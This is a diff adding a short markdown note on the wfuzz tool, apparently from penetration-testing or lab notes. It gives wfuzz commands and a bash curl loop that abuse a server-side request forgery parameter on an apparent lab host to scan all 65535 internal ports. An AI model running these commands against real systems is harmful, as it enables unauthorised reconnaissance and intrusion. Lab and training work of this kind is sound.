@@ -1,0 +1,24 @@
+### wfuzz
+##### Display payload
+`wfuzz -z help`
+##### Samples
+```
+wfuzz -c -z range,1-65535 http://10.129.1.117:60000/url.php?path=http://localhost:FUZZ
+
+--hc/hl/hw/hh N[,N]+      : Hide responses with the specified code/lines/words/chars (Use BBB for taking values from baseline)
+
+wfuzz -c -z range,1-65535 --hl 2 http://10.129.1.117:60000/url.php?path=http://localhost:FUZZ
+```
+##### Slower way Curl
+```
+#!/bin/bash
+
+for i in {0..65535}; do 
+  res=$(curl -s http://10.129.1.117:60000/url.php?path=http://localhost:${i});
+  len=$(echo $res | wc -w); 
+  if [ "$len" -gt "0" ]; then
+    echo -n "${i}: "; 
+    echo $res | tr -d "\r" | head -1 | cut -c-100; 
+  fi;
+done
+```
